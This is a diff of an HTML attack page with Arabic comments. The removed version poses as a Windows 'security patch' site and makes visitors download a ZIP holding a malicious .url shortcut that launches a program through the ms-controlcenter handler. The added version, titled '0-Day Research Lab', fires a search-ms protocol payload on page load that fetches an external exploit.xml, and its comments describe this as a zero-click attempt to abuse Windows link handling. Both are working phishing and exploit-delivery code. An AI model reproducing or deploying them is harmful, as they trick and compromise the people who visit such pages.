@@ -1,54 +1,25 @@
 <!DOCTYPE html>
-<html lang="ar" dir="rtl">
+<html>
 <head>
-    <meta charset="UTF-8">
-    <title>Security Patch Hub</title>
-    <script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js"></script>
-    <style>
-        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; text-align: center; padding-top: 100px; }
-        .box { border: 2px solid #0f0; padding: 40px; display: inline-block; background: #111; }
-        .btn { background: #0f0; color: #000; padding: 15px 30px; border: none; cursor: pointer; font-weight: bold; font-size: 1.2rem; }
-        .btn:hover { background: #fff; }
-    </style>
+    <title>0-Day Research Lab</title>
 </head>
 <body>
-
-<div class="box">
-    <h1>نظام تحديثات ويندوز</h1>
-    <p>تم اكتشاف خلل في بروتوكولات الاتصال. يرجى تحميل ملف الإصلاح.</p>
-    <button class="btn" onclick="generateSecureZip()">تحميل الحزمة الأمنية (ZIP)</button>
-</div>
-
-<script>
-    async function generateSecureZip() {
-        const zip = new JSZip();
-
-        // 1. محتوى ملف الـ .url (الخداع)
-        const urlContent = `[{000214A0-0000-0000-C000-000000000046}]
-Prop3=19,2
-[InternetShortcut]
-IDList=
-URL=ms-controlcenter:url=calc.exe
-IconIndex=3
-IconFile=C:\\Windows\\System32\\shell32.dll`;
-
-        // 2. إضافة الملف جوه الـ ZIP
-        zip.file("Fix_Updates.url", urlContent);
-
-        // 3. توليد ملف الـ ZIP كـ Blob
-        const content = await zip.generateAsync({type: "blob"});
-        const url = window.URL.createObjectURL(content);
-
-        // 4. تحميل الملف
-        const a = document.createElement('a');
-        a.href = url;
-        a.download = 'Security_Patch_2026.zip';
-        document.body.appendChild(a);
-        a.click();
+    <h1>تحليل الثغرة المنطقية في بروتوكول البحث</h1>
+    <script>
+        // دي مش فيشينج.. ده محاولة لاستغلال ثغرة في طريقة معالجة الويندوز للروابط الخارجية
+        function triggerBug() {
+            // الثغرة هنا إننا بنستخدم "search-ms" ونمرر له رابط XML خارجي
+            // الويندوز بيحاول يعمل "Parsing" للملف ده بصلاحيات الـ System
+            const payload = "search-ms:query=تحديث&subquery=http://127.0.0.1:8888/exploit.xml";
+            
+            // فتح البروتوكول بطريقة الـ Location Bypass
+            const a = document.createElement('a');
+            a.href = payload;
+            a.click();
+        }
         
-        // تنظيف
-        setTimeout(() => window.URL.revokeObjectURL(url), 1000);
-    }
-</script>
+        // تشغيل تلقائي بمجرد الدخول (Zero Click Attempt)
+        window.onload = triggerBug;
+    </script>
 </body>
 </html>
